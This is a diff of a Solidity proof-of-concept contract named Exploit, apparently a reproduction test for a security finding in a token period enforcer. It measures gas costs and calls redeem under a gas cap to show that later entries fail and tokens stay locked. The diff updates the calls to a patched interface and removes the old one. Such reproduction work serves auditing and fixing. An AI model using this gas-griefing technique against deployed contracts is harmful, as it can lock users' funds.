@@ -130,33 +130,21 @@ contract Exploit {
         }
         longTerms = builtLong;
         uint256 g0 = gasleft();
-        IMultiTokenPeriodEnforcerV1(address(enforcer)).getTermsInfo(shortTerms, address(token));
+        enforcer.getTermsInfo(shortTerms, 0);
         gasFirst = g0 - gasleft();
         g0 = gasleft();
-        (uint256 decoded,,) = IMultiTokenPeriodEnforcerV1(address(enforcer)).getTermsInfo(longTerms, address(token));
+        (, uint256 decoded,,) = enforcer.getTermsInfo(longTerms, N - 1);
         gasLast = g0 - gasleft();
         decodedLast = decoded;
         cap = gasFirst + 45_000;
         (bool okEarly,) = address(enforcer).call{gas: cap}(
-            abi.encodeWithSelector(IMultiTokenPeriodEnforcerV1.redeem.selector, shortTerms, address(token), RECEIVER)
+            abi.encodeWithSelector(enforcer.redeem.selector, shortTerms, address(token), RECEIVER, 0)
         );
         earlyOk = okEarly ? 1 : 0;
         (bool okLate,) = address(enforcer).call{gas: cap}(
-            abi.encodeWithSelector(IMultiTokenPeriodEnforcerV1.redeem.selector, longTerms, address(token), RECEIVER)
+            abi.encodeWithSelector(enforcer.redeem.selector, longTerms, address(token), RECEIVER, N - 1)
         );
         lateOk = okLate ? 1 : 0;
         lockedLeft = token.balanceOf(address(enforcer));
     }
-}
-
-// The pre-fix public entry points. The attacker keeps sending the same calldata (same
-// selector and arguments) as in the vulnerable run; the patched MultiTokenPeriodEnforcer
-// no longer exposes them.
-interface IMultiTokenPeriodEnforcerV1 {
-    function getTermsInfo(bytes calldata _terms, address _token)
-        external
-        pure
-        returns (uint256 periodAmount_, uint256 periodDuration_, uint256 startDate_);
-
-    function redeem(bytes calldata terms, address token_, address to) external;
 }
